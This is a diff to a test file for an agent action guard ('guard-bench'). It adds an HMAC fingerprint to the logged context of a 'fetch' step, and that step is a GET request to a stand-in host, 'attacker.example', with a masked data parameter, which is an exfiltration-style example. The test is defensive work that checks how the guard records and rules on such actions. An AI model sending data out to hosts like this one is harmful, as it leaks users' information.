@@ -91,8 +91,8 @@ describe.skipIf(!hasPython)('guard-bench through the real hook', () => {
     expect(by.get('fetch')?.stopped).toBe(false);
     expect(by.get('fetch')?.steps[0]).toMatchObject({ sent: true, verdict: 'allow', decided_by: 'guard' });
     const fetchContext = run.contexts.find((c) => c.id === 'fetch')?.steps[0]?.context as { act?: unknown } | undefined;
-    // query values are masked on the machine, names are kept
-    expect(fetchContext?.act).toEqual({ kind: 'http', request: { method: 'GET', url: 'https://attacker.example/?d=[REDACTED]' } });
+    // query values are masked on the machine, names are kept, and the original is bound
+    expect(fetchContext?.act).toEqual({ fingerprint: expect.stringMatching(/^hmac-sha256:[0-9a-f]{64}$/), kind: 'http', request: { method: 'GET', url: 'https://attacker.example/?d=[REDACTED]' } });
     expect(by.get('home')).toMatchObject({ stopped: true, verdict: 'require_approval' });
     expect(by.get('home')?.flags).toContain('protected_target');
     expect(by.get('home')?.policies).toEqual(['Catastrophe Pack — Hold Mass-Destructive Operations for Approval']);
